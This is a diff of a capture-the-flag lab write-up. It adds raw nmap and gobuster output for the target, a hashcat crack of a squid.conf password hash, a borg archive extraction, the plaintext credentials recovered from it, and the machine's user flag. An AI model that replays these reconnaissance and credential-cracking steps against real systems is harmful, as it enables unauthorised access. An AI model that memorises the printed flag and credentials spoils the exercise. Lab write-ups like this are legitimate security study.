@@ -59,7 +59,77 @@ Executed across five PTES phases: reconnaissance/enumeration, vulnerability anal
 Port and service discovery identified two open TCP ports: `22` (`ssh`) and `80` (`http`).
 
 ```bash
-nmap -p- -sV -T4 -oN fullscan MACHINE_IP
+**nmap -Pn -p- -sC -sV -vvv -oA nmap_full IP**
+
+root@ip-10-81-85-199:~# nmap -Pn -p- -sC -sV -vvv -oA nmap_full 10.81.139.185
+Starting Nmap 7.94SVN ( https://nmap.org ) at 2026-12-15 16:44 UTC
+NSE: Loaded 156 scripts for scanning.
+NSE: Script Pre-scanning.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 16:44
+Completed NSE at 16:44, 0.00s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 16:44
+Completed NSE at 16:44, 0.00s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 16:44
+Completed NSE at 16:44, 0.01s elapsed
+Initiating Parallel DNS resolution of 1 host. at 16:44
+Completed Parallel DNS resolution of 1 host. at 16:44, 0.00s elapsed
+DNS resolution of 1 IPs took 0.00s. Mode: Async [#: 1, OK: 1, NX: 0, DR: 0, SF: 0, TR: 1, CN: 0]
+Initiating SYN Stealth Scan at 16:44
+Scanning ip-10-81-139-185.eu-west-1.compute.internal (10.81.139.185) [65535 ports]
+Discovered open port 80/tcp on 10.81.139.185
+Discovered open port 22/tcp on 10.81.139.185
+Completed SYN Stealth Scan at 16:44, 2.13s elapsed (65535 total ports)
+Initiating Service scan at 16:44
+Scanning 2 services on ip-10-81-139-185.eu-west-1.compute.internal (10.81.139.185)
+Warning: Hit PCRE_ERROR_MATCHLIMIT when probing for service http with the regex '^HTTP/1\.1 \d\d\d (?:[^\r\n]*\r\n(?!\r\n))*?.*\r\nServer: Virata-EmWeb/R([\d_]+)\r\nContent-Type: text/html; ?charset=UTF-8\r\nExpires: .*<title>HP (Color |)LaserJet ([\w._ -]+)&nbsp;&nbsp;&nbsp;'
+Completed Service scan at 16:44, 6.08s elapsed (2 services on 1 host)
+NSE: Script scanning 10.81.139.185.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 16:44
+Completed NSE at 16:44, 0.28s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 16:44
+Completed NSE at 16:44, 0.03s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 16:44
+Completed NSE at 16:44, 0.01s elapsed
+Nmap scan report for ip-10-81-139-185.eu-west-1.compute.internal (10.81.139.185)
+Host is up, received user-set (0.00053s latency).
+Scanned at 2026-12-15 16:44:47 UTC for 8s
+Not shown: 65533 closed tcp ports (reset)
+PORT   STATE SERVICE REASON         VERSION
+22/tcp open  ssh     syn-ack ttl 64 OpenSSH 7.2p2 Ubuntu 4ubuntu2.10 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey: 
+|   2048 db:b2:70:f3:07:ac:32:00:3f:81:b8:d0:3a:89:f3:65 (RSA)
+| ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQCtLmojJ45opVBHg89gyhjnTTwgEf8lVKKbUfVwmfqYP9gU3fWZD05rB/4p/qSoPbsGWvDUlSTUYMDcxNqaADH/nk58URDIiFMEM6dTiMa0grcKC5u4NRxOCtZGHTrZfiYLQKQkBsbmjbb5qpcuhYo/tzhVXsrr592Uph4iiUx8zhgfYhqgtehMG+UhzQRjnOBQ6GZmI4NyLQtHq7jSeu7ykqS9KEdkgwbBlGnDrC7ke1I9352lBb7jlsL/amXt2uiRrBgsmz2AuF+ylGha97t6JkueMYHih4Pgn4X0WnwrcUOrY7q9bxB1jQx6laHrExPbz+7/Na9huvDkLFkr5Soh
+|   256 68:e6:85:2f:69:65:5b:e7:c6:31:2c:8e:41:67:d7:ba (ECDSA)
+| ecdsa-sha2-nistp256 AAAAE2VjZHNhLXNoYTItbmlzdHAyNTYAAAAIbmlzdHAyNTYAAABBBB5OB3VYSlOPJbOwXHV/je/alwaaJ8qljr3iLnKKGkwC4+PtH7IhMCAC3vim719GDimVEEGdQPbxUF6eH2QZb20=
+|   256 56:2c:79:92:ca:23:c3:91:49:35:fa:dd:69:7c:ca:ab (ED25519)
+|_ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIKlr5id6IfMeWb2ZC+LelPmOMm9S8ugHG2TtZ5HpFuZQ
+80/tcp open  http    syn-ack ttl 64 Apache httpd 2.4.18 ((Ubuntu))
+| http-methods: 
+|_  Supported Methods: POST OPTIONS GET HEAD
+|_http-server-header: Apache/2.4.18 (Ubuntu)
+|_http-title: Apache2 Ubuntu Default Page: It works
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+NSE: Script Post-scanning.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 16:44
+Completed NSE at 16:44, 0.00s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 16:44
+Completed NSE at 16:44, 0.00s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 16:44
+Completed NSE at 16:44, 0.00s elapsed
+Read data files from: /usr/bin/../share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 9.18 seconds
+           Raw packets sent: 65535 (2.884MB) | Rcvd: 65535 (2.621MB)
 ```
 
 | Port | Protocol | Service | Notes |
@@ -78,44 +148,73 @@ nmap -p- -sV -T4 -oN fullscan MACHINE_IP
 Directory review identified `/admin/` (with `/admin/admin.html` referencing candidate users and `archive.tar` / `music_archive`) and `/etc/` exposure.
 
 ```bash
-gobuster dir -u http://MACHINE_IP -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt
-```
+**gobuster dir -u http://10.81.139.185 -w /usr/share/wordlists/dirb/common.txt**
+root@ip-10-81-85-199:~# gobuster dir -u http://10.81.139.185 -w /usr/share/wordlists/dirb/common.txt
+===============================================================
+Gobuster v3.6
+by OJ Reeves (@TheColonial) & Christian Mehlmauer (@firefart)
+===============================================================
+[+] Url:                     http://10.81.139.185
+[+] Method:                  GET
+[+] Threads:                 10
+[+] Wordlist:                /usr/share/wordlists/dirb/common.txt
+[+] Negative Status codes:   404
+[+] User Agent:              gobuster/3.6
+[+] Timeout:                 10s
+===============================================================
+Starting gobuster in directory enumeration mode
+===============================================================
+/.htaccess            (Status: 403) [Size: 278]
+/.htpasswd            (Status: 403) [Size: 278]
+/.hta                 (Status: 403) [Size: 278]
+/admin                (Status: 301) [Size: 314] [--> http://10.81.139.185/admin/]
+/etc                  (Status: 301) [Size: 312] [--> http://10.81.139.185/etc/]
+/index.html           (Status: 200) [Size: 11321]
+/server-status        (Status: 403) [Size: 278]
+Progress: 4614 / 4615 (99.98%)
+===============================================================
+Finished
+===============================================================
 
+```
+**http://10.81.139.185/admin/
+**
+<img width="1050" height="835" alt="image" src="https://github.com/user-attachments/assets/df1de9b6-2b07-4f06-b5c3-fca3d4b6e3e3" />
+
+view-source:http://10.81.139.185/admin/#
+<img width="1054" height="823" alt="image" src="https://github.com/user-attachments/assets/a6d2c8ab-98fd-472a-9cb4-cd292f6718e4" />
+
+squid 'te tikladiktan sonra passwd dosyasi otomatik gorunecektir.
+<img width="876" height="319" alt="image" src="https://github.com/user-attachments/assets/8af24912-2bd1-424b-8284-6a7e5c255164" />
+
+<img width="729" height="398" alt="image" src="https://github.com/user-attachments/assets/0fce22cb-7565-4bfe-9ecf-40f8fdf78124" />
+
+<img width="764" height="204" alt="image" src="https://github.com/user-attachments/assets/7dcc8abf-0617-46dd-8124-54ef9acbb769" />
+
+Password Extraction
+
+Identified hash in squid.conf: music_archive:$apr1$BpZ.Q.1m$F0qqPwHSOG50URuOVQTTn..
+Cracked hash with hashcat:
+hashcat --force -m 1600 -a 0 hash /home/kali/rockyou.txt
+$apr1$BpZ.Q.1m$F0qqPwHSOG50URuOVQTTn.:squidward
+Extracted Borg archive:
+borg extract /path/to/archive::music_archive with password squidward.
+Found note.txt in home/alex/Documents with credentials: alex:S3cretP@s3
 > **Assessment:** Exposed paths and archive clues guided subsequent backup and credential review.
 
 [Back to Table of Contents](#table-of-contents)
 
 ---
 
-### 3.3 Sensitive Data Exposure — Backup Archive Analysis
+### 3.3 Hydra
 
-Extracting `archive.tar` revealed a BorgBackup repository structure, while `/etc/squid/squid.conf` contained an `$apr1$` hash for `music_archive` susceptible to offline dictionary testing.
 
-```bash
-tar -xvf archive.tar
-```
-
-> **Assessment:** Leaked hashes and weak passphrases undermined backup confidentiality.
 
 [Back to Table of Contents](#table-of-contents)
 
 ---
 
-### 3.4 Credential Harvesting — BorgBackup Repository Extraction
-
-Extracting the repository exposed plaintext credentials for `alex` in `/home/alex/Documents/note.txt`.
-
-```bash
-borg extract /path/to/final_archive::music_archive
-```
-
-> **Assessment:** Plaintext credentials inside backups allow single-layer compromise to cascade.
-
-[Back to Table of Contents](#table-of-contents)
-
----
-
-### 3.5 Initial Access — SSH Authentication
+### 3.4 Initial Access — SSH Authentication
 
 Authenticated via SSH as `alex` and retrieved `user.txt` (`flag{1_hop3_y0u_ke3p_th3_arch1v3s_saf3}`).
 
